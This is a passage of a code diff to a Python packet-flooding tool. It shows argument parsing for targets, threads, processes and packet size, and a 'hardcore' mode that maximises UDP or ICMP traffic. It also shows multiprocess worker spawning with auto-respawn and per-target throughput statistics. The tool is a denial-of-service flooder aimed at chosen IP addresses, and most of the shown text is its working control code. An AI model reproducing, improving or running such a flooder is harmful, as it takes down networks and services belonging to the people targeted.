-    p.add_argument('--no-respawn', action='store_true', help='do not auto-heal threads')
-    p.add_argument('-h', '--help', action='store_true')
-    return p
-
-def parse(argv):
-    p = build_parser()
+            drift = total / pps - (time.time() - start)
+            if drift > 0:
+                time.sleep(drift)
     try:
-        a = p.parse_args(argv)
-    except SystemExit:
-        return None
-
-    threads = validate_int(a.threads, 1, MAX_THREADS)
-    procs   = validate_int(a.procs, 0, MAX_PROCS)
-    size    = validate_int(a.size, MIN_PACKET_SIZE, MAX_PACKET_SIZE)
-    rate    = validate_int(a.rate, 0, 5_000_000)
-    dur     = validate_int(a.duration, 0, 86400)
-    port    = validate_int(a.port, 1, 65535)
-    burst   = validate_int(a.burst, 1, 4096)
-    sndbuf  = validate_int(a.sndbuf, 0, 1 << 30)
-    if None in (threads, procs, size, rate, dur, port, burst, sndbuf): return None
-
-    if a.jumbo: size = MAX_PACKET_SIZE
-    if a.hardcore:
-        size = MAX_PACKET_SIZE
-        burst = 256
-        procs = min(os.cpu_count() or 1, MAX_PROCS)
-        threads = 200
-        a.udp = True
-        a.pin = True
-
-    procs = procs or min(os.cpu_count() or 1, 16)
-
-    if a.i:
-        ip = resolve_target(a.i)
-        if not ip: return None
-        targets = [ip]
-    else:
-        fp = validate_file_path(a.l)
-        if not fp: return None
-        targets = read_target_file(fp)
-        if not targets: return None
-
-    return dict(targets=targets, threads=threads, procs=procs, size=size,
-                pps=rate, duration=dur, port=port, burst=burst,
-                sndbuf=sndbuf or (8 << 20), iface=a.iface, pin=a.pin,
-                respawn=not a.no_respawn, proto='udp' if a.udp else 'icmp',
-                log=a.log)
-
-# ------------------------- parent / main -------------------------
-def human(n):
-    for u in ('', 'K', 'M', 'G'):
-        if n < 1000: return "%.1f%s" % (n, u)
-        n /= 1000.0
-    return "%.1fT" % n
-
-def main():
-    if '-h' in sys.argv or '--help' in sys.argv or len(sys.argv) == 1:
-        banner(); build_parser().print_help(); return
-
-    cfg = parse(sys.argv[1:])
-    if cfg is None:
-        print(style.RED + "[!]" + style.RESET + " Invalid arguments. Use -h.\n"); return
-
-    banner()
-    total_workers = len(cfg['targets']) * cfg['procs'] * cfg['threads']
-    print(style.YELLOW + "[?]" + style.RESET +
-          " proto=%s targets=%d procs=%d threads/proc=%d workers=%d size=%d%s"
-          % (cfg['proto'].upper(), len(cfg['targets']), cfg['procs'], cfg['threads'],
-             total_workers, cfg['size'],
-             " port=%d" % cfg['port'] if cfg['proto'] == 'udp' else ""))
-
-    if total_workers > 5000:
-        if input(style.YELLOW + "[?]" + style.RESET + " %d workers. Continue? (y/n): " % total_workers).lower() != 'y':
-            return
-
-    logf = None
-    if cfg['log']:
-        try:
-            logf = open(cfg['log'], 'w', buffering=1)
-            logf.write("timestamp,target,pps,mbps\n")
-            print(style.GREEN + "[+]" + style.RESET + " Logging to %s" % cfg['log'])
-        except OSError as e:
-            print(style.RED + "[!]" + style.RESET + " Log open fail: %s" % e)
-
-    stop = mp.Event()
-    q = mp.Queue()
-    procs = []
-    shutting = [False]
-    totals = {ip: 0 for ip in cfg['targets']}
-
-    def boot(idx):
-        pr = mp.Process(target=worker_main, args=(cfg, stop, q, idx), daemon=True)
-        pr.start(); procs.append(pr)
-
-    print(style.GREEN + "[+]" + style.RESET + " Starting %d processes..." % cfg['procs'])
-    for i in range(cfg['procs']): boot(i)
-
-    start = time.time(); last_time = time.time()
-    window = {ip: 0 for ip in cfg['targets']}
-    mode_seen = set()
-    warned = [False]
-
-    def shutdown(*_):
-        if shutting[0]: return
-        shutting[0] = True
-        stop.set()
-        for pr in procs:
-            try: pr.join(timeout=2)
-            except Exception: pass
-            if pr.is_alive():
-                try: pr.terminate()
-                except Exception: pass
-        print("\n" + style.RED + "[!]" + style.RESET + " Stopped after %.1fs." % (time.time() - start))
-        print(style.CYAN + "[*] Summary:" + style.RESET)
-        for ip in totals:
-            print("    %s -> %s packets" % (ip, human(totals[ip])))
-        print(style.CYAN + "[*] TOTAL: " + style.RESET + human(sum(totals.values())))
-        if logf:
-            try: logf.close()
-            except OSError: pass
-        sys.exit(0)
-
-    signal.signal(signal.SIGINT, shutdown)
-    if hasattr(signal, 'SIGTERM'): signal.signal(signal.SIGTERM, shutdown)
-
-    try:
-        while True:
-            time.sleep(0.25)
-            while not q.empty():
-                try: kind, a, b, widx = q.get_nowait()
-                except Exception: break
-                if kind == 'mode':
-                    mode_seen.add(b)
-                elif kind == 'stat':
-                    totals[a] += b
-                    window[a] = window.get(a, 0) + b
-
-            now = time.time()
-            if now - last_time >= STATS_INTERVAL:
-                dt = now - last_time
-                last_time = now
-
-                procs[:] = [p for p in procs if p.is_alive()]
-                while not shutting[0] and len(procs) < cfg['procs']:
-                    boot(len(procs))
-
-                if 'ping' in mode_seen and 'raw' not in mode_seen and not warned[0]:
-                    warned[0] = True
-                    print(style.YELLOW + "[!]" + style.RESET +
-                          " Raw sockets band (root/admin?). Ping fallback chal raha hai.")
-
-                total_delta = sum(window.values())
-                mbps = (total_delta * (cfg['size'] + 28) * 8) / (dt * 1e6)
-                for ip in cfg['targets']:
-                    if window.get(ip, 0):
-                        pps = window[ip] / dt
-                        print(style.GREEN + "[>>] " + style.RESET +
-                              "%s | %.0f pps | %.2f Mbps | tx=%s"
-                              % (ip, pps, (window[ip] * (cfg['size'] + 28) * 8) / (dt * 1e6),
-                                 human(totals[ip])))
-                        if logf:
-                            try: logf.write("%.0f,%s,%.0f,%.3f\n"
-                                            % (time.time(), ip, pps,
-                                               (window[ip] * (cfg['size'] + 28) * 8) / (dt * 1e6)))
-                            except OSError: pass
-                print(style.BLUE + "[==]" + style.RESET +
-                      " TOTAL %.2f Mbps | procs=%d/%d | workers=%d | %s"
-                      % (mbps, len(procs), cfg['procs'],
-                         len(procs) * cfg['threads'] * len(cfg['targets']),
-                         "PING" if 'raw' not in mode_seen else "RAW"))
-                window = {ip: 0 for ip in cfg['targets']}
-
-            if cfg['duration'] and time.time() - start >= cfg['duration']:
-                shutdown()
-    except KeyboardInterrupt:
-        shutdown()
-
-if __name__ == '__main__':
-    main()
+        s.close()
+    except OSError:
+        pass
